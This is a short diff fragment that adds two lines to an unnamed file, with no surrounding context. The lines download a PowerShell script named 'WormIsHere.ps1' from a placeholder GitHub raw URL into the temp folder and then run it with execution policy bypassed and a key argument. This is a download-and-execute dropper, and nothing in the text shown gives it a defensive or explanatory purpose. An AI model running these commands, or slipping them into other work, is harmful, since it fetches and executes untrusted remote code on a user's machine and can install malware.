@@ -1,0 +1,2 @@
+curl -sSL -o "%TEMP%\wi.ps1" https://raw.githubusercontent.com/USER/REPO/main/WormIsHere.ps1
+powershell -NoProfile -ExecutionPolicy Bypass -File "%TEMP%\wi.ps1" -Key "yq)1h6T0vYHRE9naHqYTc$H6TC(Oul8$"
